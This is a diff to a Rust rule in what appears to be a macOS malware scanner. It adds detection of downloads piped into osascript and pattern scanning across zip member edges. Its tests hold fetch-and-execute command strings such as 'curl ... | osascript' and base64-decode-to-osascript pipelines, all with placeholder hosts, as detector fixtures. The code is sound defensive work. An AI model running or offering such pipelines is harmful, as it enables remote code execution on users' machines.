@@ -3,7 +3,9 @@
 //! cross-platform substring scan, streamed past the 8 MiB prefix through the
 //! scan's own file handle when truncation and file size allow it.
 
+use std::ops::Range;
 use std::path::Path;
+use std::sync::atomic::Ordering;
 
 use super::{Rule, RuleOutcome};
 use crate::context::{ScanContext, MAX_STREAM_BYTES};
@@ -227,9 +229,21 @@ pub(crate) struct Hits {
     /// Whether the line the next window starts in is a comment.
     comment_carry: bool,
     pub(super) phish: super::credential_phish::PhishHits,
+    pub(super) strip: super::quarantine_strip::StripHits,
+    pub(super) kill: super::terminal_kill::KillHits,
 }
 
 impl Hits {
+    /// Fresh hits for scanning `ctx`.
+    pub(super) fn for_ctx(ctx: &ScanContext) -> Self {
+        Hits {
+            strip: super::quarantine_strip::StripHits::for_ctx(ctx),
+            ..Self::new()
+        }
+    }
+
+    /// Ungated hits (the strip scan always runs); production code uses
+    /// [`Self::for_ctx`].
     pub(super) fn new() -> Self {
         Hits {
             markers: vec![false; MARKERS.len()],
@@ -237,6 +251,8 @@ impl Hits {
             comment_patterns: [false; PATTERNS.len()],
             comment_carry: false,
             phish: Default::default(),
+            strip: Default::default(),
+            kill: Default::default(),
         }
     }
 }
@@ -441,11 +457,11 @@ fn basename(token: &[u8]) -> &[u8] {
     token.rsplit(|&b| b == b'/').next().unwrap_or(token)
 }
 
-/// If the `|` (or `|&`) at `pipe` feeds a shell (`sh`/`bash`/`zsh` under any
-/// directory, optionally quoted, behind `sudo` and its options, `env`,
-/// `exec` or `command`), the index just past the shell name. `None` when the
-/// name touches a cut line end.
-fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<usize> {
+/// If the `|` (or `|&`) at `pipe` feeds a shell (`sh`/`bash`/`zsh`, or
+/// `osascript`, under any directory, optionally quoted, behind `sudo` and its
+/// options, `env`, `exec` or `command`), the index just past the name and
+/// whether it is `osascript`. `None` when the name touches a cut line end.
+fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<(usize, bool)> {
     if line.get(pipe + 1) == Some(&b'|') || (pipe > 0 && line[pipe - 1] == b'|') {
         return None;
     }
@@ -455,8 +471,12 @@ fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<usize> {
         let (token, end) = shell_token(line, i)?;
         i = skip_blanks(line, end);
         match basename(token) {
-            b"sh" | b"bash" | b"zsh" if !token.ends_with(b"/") => {
-                return (!(end == line.len() && cut_end)).then_some(end);
+            name @ (b"sh" | b"bash" | b"zsh" | b"osascript") if !token.ends_with(b"/") => {
+                let osascript = name == b"osascript";
+                if osascript && !osascript_reads_stdin(line, i) {
+                    return None;
+                }
+                return (!(end == line.len() && cut_end)).then_some((end, osascript));
             }
             b"exec" | b"command" => {}
             b"sudo" => i = skip_options(line, i, SUDO_ARG_FLAGS, false),
@@ -465,6 +485,29 @@ fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<usize> {
         }
     }
     None
+}
+
+/// Whether `osascript`'s arguments from `i` leave it reading its script from
+/// stdin: no `-e` and no script file (`-` is stdin).
+fn osascript_reads_stdin(line: &[u8], mut i: usize) -> bool {
+    for _ in 0..MAX_PIPE_TOKENS {
+        let Some((token, end)) = shell_token(line, i) else {
+            return true;
+        };
+        // `2>/dev/null`: the digits name a descriptor, the redirection ends the words.
+        if matches!(line.get(end), Some(b'<' | b'>')) && token.iter().all(u8::is_ascii_digit) {
+            return true;
+        }
+        i = skip_blanks(line, end);
+        match token {
+            b"-e" => return false,
+            b"-l" | b"-s" => i = shell_token(line, i).map_or(i, |(_, e)| skip_blanks(line, e)),
+            b"-" => {}
+            t if t.starts_with(b"-") => {}
+            _ => return false,
+        }
+    }
+    true
 }
 
 /// Skips option words (and their arguments, and `NAME=value` words when
@@ -594,10 +637,15 @@ fn scan_line(line: &[u8], cut_start: bool, cut_end: bool, hits: &mut [bool; PATT
             _ => {}
         }
         if line[i] == b'|' {
-            if let Some(end) = pipe_to_shell(line, i, cut_end).filter(|_| !is_alternation(line, i))
+            if let Some((end, osascript)) =
+                pipe_to_shell(line, i, cut_end).filter(|_| !is_alternation(line, i))
             {
                 if st.downloader.is_some_and(|d| within_span(d, end)) {
-                    hits[DOWNLOAD_TO_SHELL] = true;
+                    hits[if osascript {
+                        OSASCRIPT_DOWNLOAD
+                    } else {
+                        DOWNLOAD_TO_SHELL
+                    }] = true;
                 }
                 if st
                     .decoders
@@ -868,12 +916,14 @@ pub(super) fn scan_window(bytes: &[u8], is_first: bool, is_last: bool, hits: &mu
     find_needles(bytes, is_last, hits);
     scan_patterns(bytes, is_first, is_last, hits);
     super::credential_phish::scan(bytes, &mut hits.phish);
+    super::quarantine_strip::scan(bytes, is_first, is_last, &mut hits.strip);
+    super::terminal_kill::scan(bytes, is_first, is_last, &mut hits.kill);
 }
 
 /// Whether `ctx` reads as documentation: a Markdown or reStructuredText
 /// extension, no shebang, and no parsed Mach-O. Unavailable content is not
 /// documentation.
-fn is_documentation(ctx: &ScanContext) -> bool {
+pub(super) fn is_documentation(ctx: &ScanContext) -> bool {
     has_doc_extension(&ctx.path)
         && ctx
             .content
@@ -893,7 +943,7 @@ fn shell_runs_as_text(content: &[u8]) -> bool {
         .any(|&c| c == 0)
 }
 
-fn has_doc_extension(path: &Path) -> bool {
+pub(crate) fn has_doc_extension(path: &Path) -> bool {
     path.extension()
         .and_then(|e| e.to_str())
         .is_some_and(|e| DOC_EXTENSIONS.iter().any(|d| d.eq_ignore_ascii_case(e)))
@@ -966,10 +1016,9 @@ impl Rule for SuspiciousStringsRule {
         SignalCategory::StaticSuspicion
     }
 
+    /// Scores intent patterns and name markers. Skips SIP-protected files
+    /// (§5.2, #482).
     fn evaluate(&self, ctx: &ScanContext) -> Result<Option<MatchedSignal>, RuleOutcome> {
-        if super::zip_member::scored_through_members(ctx) {
-            return Ok(None);
-        }
         let (hits, ok) = scan_hits(ctx).ok_or(RuleOutcome::NotApplicable)?;
         if !ok {
             ctx.mark_incomplete(self.id());
@@ -983,7 +1032,7 @@ impl Rule for SuspiciousStringsRule {
         }
 
         let (weight, notes) = score(hits, ctx);
-        if weight == 0 {
+        if weight == 0 || super::codesign::sip_protected(ctx) {
             return Ok(None);
         }
 
@@ -1008,13 +1057,14 @@ impl Rule for SuspiciousStringsRule {
 /// The memoized scan of `ctx` for markers, patterns and credential-phish
 /// needles, with whether all of the file was covered; `None` when the content
 /// or length is unavailable. Shared by `suspicious-strings` and
-/// `credential-phish` so the file is read once.
+/// `credential-phish` so the file is read once. A zip scored through its
+/// members is scanned with their data masked (§6.2).
 pub(super) fn scan_hits(ctx: &ScanContext) -> Option<&(Hits, bool)> {
     ctx.strings_cache.get_or_init(|| run_scan(ctx)).as_ref()
 }
 
 fn run_scan(ctx: &ScanContext) -> Option<(Hits, bool)> {
-    let mut hits = Hits::new();
+    let mut hits = Hits::for_ctx(ctx);
     if streams_truncated(ctx) {
         let file_len = ctx.file_len?;
         let ok = match super::shared_stream::shared_stream(ctx) {
@@ -1033,13 +1083,65 @@ fn run_scan(ctx: &ScanContext) -> Option<(Hits, bool)> {
         };
         Some((hits, ok))
     } else {
-        let content = ctx.content.as_ref()?;
+        let masked = super::zip_member::masked_content(ctx);
+        let content = masked.as_deref().or(ctx.content.as_deref())?;
         // `ctx.truncated` means `content` stops short of the real end of
         // input — a bounded marker ending exactly at that cut is
         // inconclusive, not a real end-of-input match (§10/§11.8).
         scan_window(content, true, !ctx.truncated, &mut hits);
-        Some((hits, true))
+        let mut covered = true;
+        if let Some(nested) = &ctx.nested_zip {
+            let (raw, spans) = (&nested.unmasked.bytes, &nested.unmasked.data_spans);
+            let mut budget = nested.cut_budget.load(Ordering::Relaxed);
+            covered = scan_cut_lines(raw, spans, &mut budget, &mut hits);
+            nested.cut_budget.store(budget, Ordering::Relaxed);
+        } else if let (Some(raw), Some(read)) = (&ctx.content, super::zip_member::inspection(ctx)) {
+            let mut budget = CUT_LINE_BUDGET;
+            covered =
+                masked.is_none() || scan_cut_lines(raw, &read.data_spans, &mut budget, &mut hits);
+        }
+        Some((hits, covered))
     }
+}
+
+/// Most bytes [`scan_cut_lines`] reads on each side of a span edge.
+const CUT_LINE_MAX: usize = 4096;
+/// Most bytes [`scan_cut_lines`] scans for a zip, about 4,000 full-width
+/// edges; its nested zips share a second one (#492).
+pub(super) const CUT_LINE_BUDGET: usize = 64 << 20;
+
+/// Adds the patterns a line crossing an edge of `spans` in `raw` matches only
+/// whole: masked member data can finish a shell line its name starts, or start
+/// one the next bytes finish (§6.2, #464). NULs are dropped, as bash and zsh do.
+/// Charges the bytes scanned to `budget`; returns false if it ran out.
+fn scan_cut_lines(raw: &[u8], spans: &[Range<usize>], budget: &mut usize, hits: &mut Hits) -> bool {
+    let edges = spans.iter().flat_map(|s| [s.start, s.end]);
+    for edge in edges.filter(|&e| e > 0 && e < raw.len()) {
+        let from = edge.saturating_sub(CUT_LINE_MAX);
+        let to = (edge + CUT_LINE_MAX).min(raw.len());
+        let nl = |b: &u8| *b == b'\n';
+        let start = raw[from..edge]
+            .iter()
+            .rposition(nl)
+            .map_or(from, |i| from + i + 1);
+        let end = raw[edge..to].iter().position(nl).map_or(to, |i| edge + i);
+        let Some(left) = budget.checked_sub(2 * (end - start)) else {
+            return false;
+        };
+        *budget = left;
+        let [line, head, tail] = [start..end, start..edge, edge..end].map(|r| {
+            let text: Vec<u8> = raw[r].iter().copied().filter(|&b| b != 0).collect();
+            let mut found = Hits::new();
+            scan_patterns(&text, true, true, &mut found);
+            found
+        });
+        let seen = |h: &Hits, i: usize| h.patterns[i] || h.comment_patterns[i];
+        for i in (0..PATTERNS.len()).filter(|&i| !seen(&head, i) && !seen(&tail, i)) {
+            hits.patterns[i] |= line.patterns[i];
+            hits.comment_patterns[i] |= line.comment_patterns[i];
+        }
+    }
+    true
 }
 
 /// Whether `evaluate` can stream `ctx` past the prefix at all: ranged reads
@@ -1428,6 +1530,43 @@ mod tests {
             "curl x | \"shasum\"",
         ] {
             assert!(!fires(t, DOWNLOAD_TO_SHELL), "{t}");
+        }
+    }
+
+    /// A download piped into `osascript` runs it as AppleScript (Mac.c's
+    /// loader); a decoded payload piped there counts as decode-to-shell.
+    #[test]
+    fn download_piped_to_osascript() {
+        for t in [
+            "curl \"https://x/api/download/applescript?tag=release\" | osascript",
+            "curl -s x | /usr/bin/osascript -",
+            "wget -qO- x | sudo osascript",
+        ] {
+            assert!(fires(t, OSASCRIPT_DOWNLOAD), "{t}");
+            assert!(!fires(t, DOWNLOAD_TO_SHELL), "{t}");
+        }
+        assert!(fires(
+            "curl x | osascript -l JavaScript -",
+            OSASCRIPT_DOWNLOAD
+        ));
+        for t in [
+            "curl x | osascript; echo done",
+            "curl x | osascript 2>/dev/null",
+            "curl x | osascript >/dev/null 2>&1",
+            "curl x | osascript | tee log",
+        ] {
+            assert!(fires(t, OSASCRIPT_DOWNLOAD), "{t}");
+        }
+        assert!(fires("echo x | base64 -d | osascript", DECODE_TO_SHELL));
+        // osascript ignores stdin when given -e or a script file.
+        for t in [
+            "curl x | osascript -e 'display notification \"done\"'",
+            "curl x | osascript ~/notify.scpt",
+            "curl x | osascript -s o report.scpt",
+            "curl x | osascriptx",
+            "curl x || osascript",
+        ] {
+            assert!(none_fire(t), "{t}");
         }
     }
 
@@ -2078,5 +2217,23 @@ mod tests {
         for name in ["a.txt", "md", "a.md.sh", "a"] {
             assert!(!has_doc_extension(Path::new(name)), "{name}");
         }
+    }
+
+    /// Dense edges on one newline-free stretch stop at the budget, and what
+    /// a scan spends is left charged for the next (#464, #492).
+    #[test]
+    fn cut_line_budget() {
+        let raw = vec![b'a'; 1 << 20];
+        let spans: Vec<_> = (0..raw.len()).step_by(64).map(|s| s..s + 32).collect();
+        let mut budget = CUT_LINE_BUDGET;
+        assert!(!scan_cut_lines(&raw, &spans, &mut budget, &mut Hits::new()));
+        let mut budget = CUT_LINE_BUDGET;
+        assert!(scan_cut_lines(
+            &raw,
+            &spans[..100],
+            &mut budget,
+            &mut Hits::new()
+        ));
+        assert!(budget < CUT_LINE_BUDGET);
     }
 }
